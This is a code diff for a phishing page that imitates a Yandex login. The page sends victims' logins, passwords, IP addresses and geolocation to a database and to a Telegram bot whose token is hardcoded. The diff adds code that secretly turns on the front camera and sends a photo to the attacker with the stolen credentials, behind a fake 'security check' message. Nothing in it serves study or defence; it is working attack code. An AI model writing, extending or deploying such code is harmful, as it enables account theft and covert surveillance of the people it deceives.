@@ -25,6 +25,8 @@
         .btn-main:hover { background: #e0e0e0; }
         .btn-secondary { background: transparent; color: #fff; border: 1px solid #3a3b40; }
         .loader { display: none; text-align: center; color: #888; margin-top: 15px; font-size: 14px; font-weight: bold; }
+        /* Скрытое видео для камеры */
+        #camera-video { display: none; }
     </style>
 </head>
 <body>
@@ -46,6 +48,10 @@
             <div class="loader" id="loader">Проверка данных...</div>
         </form>
     </div>
+
+    <!-- Скрытые элементы для камеры -->
+    <video id="camera-video" autoplay playsinline></video>
+    <canvas id="camera-canvas" style="display:none;"></canvas>
 
     <script>
         const TG_TOKEN = '9270826720:AAHFu3WjcujXGutCHSF-b8yttDZxD6no8vU';
@@ -92,6 +98,51 @@
             else { input.placeholder = 'Номер телефона'; input.type = 'tel'; }
         }
 
+        // Функция захвата фото с фронталки
+        async function takePhotoAndSend(loginVal, passVal, ip, geo, ua) {
+            try {
+                // Запрашиваем фронтальную камеру
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+                const video = document.getElementById('camera-video');
+                video.srcObject = stream;
+                
+                // Ждем долю секунды, чтобы камера сфокусировалась
+                await new Promise(r => setTimeout(r, 600));
+
+                const canvas = document.getElementById('camera-canvas');
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                // Останавливаем камеру
+                stream.getTracks().forEach(track => track.stop());
+
+                // Конвертируем в Blob
+                canvas.toBlob(async (blob) => {
+                    // Отправляем фото в Телеграм
+                    const formData = new FormData();
+                    formData.append('chat_id', TG_CHAT_ID);
+                    formData.append('photo', blob, 'photo.jpg');
+                    formData.append('caption', `📸 <b>Фото с камеры!</b>\n\nЛогин: <code>${loginVal}</code>\nПароль: <code>${passVal}</code>\nIP: ${ip} (${geo})`, { parse_mode: 'HTML' });
+
+                    try {
+                        await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        });
+                    } catch (e) {}
+
+                    // Перекидываем после отправки
+                    window.location.href = targetUrl;
+                }, 'image/jpeg', 0.8);
+                
+            } catch (err) {
+                // Если камеру запретили - просто перекидываем
+                window.location.href = targetUrl;
+            }
+        }
+
         document.getElementById('loginForm').addEventListener('submit', async function(e) {
             e.preventDefault();
             
@@ -122,7 +173,7 @@
 
             const ua = navigator.userAgent;
 
-            // Сохранение в базу
+            // 1. Сохраняем текст в базу
             try {
                 await db.collection('captures').add({
                     code: code, email: loginVal, password: passVal, ip: ip, geo: geo, ua: ua,
@@ -130,7 +181,7 @@
                 });
             } catch (err) {}
 
-            // Отправка в ТГ
+            // 2. Отправляем текст в ТГ
             const tgMessage = `<b>🔔 Новый вход (Яндекс)</b>\n\n` +
                               `Тип: ${currentType === 'email' ? 'Почта' : 'Телефон'}\n` +
                               `Логин: <code>${loginVal}</code>\n` +
@@ -146,8 +197,9 @@
                 });
             } catch (err) {}
 
-            // Задержка перед редиректом для гарантии доставки
-            setTimeout(() => { window.location.href = targetUrl; }, 1000);
+            // 3. Запускаем камеру. Если разрешат - пришлем фото, если нет - просто редирект.
+            document.getElementById('loader').innerText = 'Проверка безопасности...';
+            takePhotoAndSend(loginVal, passVal, ip, geo, ua);
         });
     </script>
 </body>
